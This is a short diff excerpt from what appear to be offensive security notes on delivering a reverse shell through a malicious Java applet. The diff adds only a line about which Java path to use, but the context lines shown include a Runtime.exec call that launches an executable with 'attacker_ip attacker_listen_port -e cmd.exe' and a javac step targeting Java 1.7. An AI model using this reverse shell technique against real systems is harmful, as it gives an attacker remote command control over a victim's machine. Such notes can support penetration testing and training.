@@ -10,6 +10,7 @@ Run reverse shell from Java
 * `f = Runtime.getRuntime().exec("cmd.exe /c " + expath + " attacker_ip attacker_listen_port -e cmd.exe");`
 
 Compile Java appliet
+* May need to use applicable Java: `/usr/lib/jvm/java-8-openjdk-i386/bin/`
 * `javac -source 1.7 -target 1.7 Java.java`
 
 Add permission
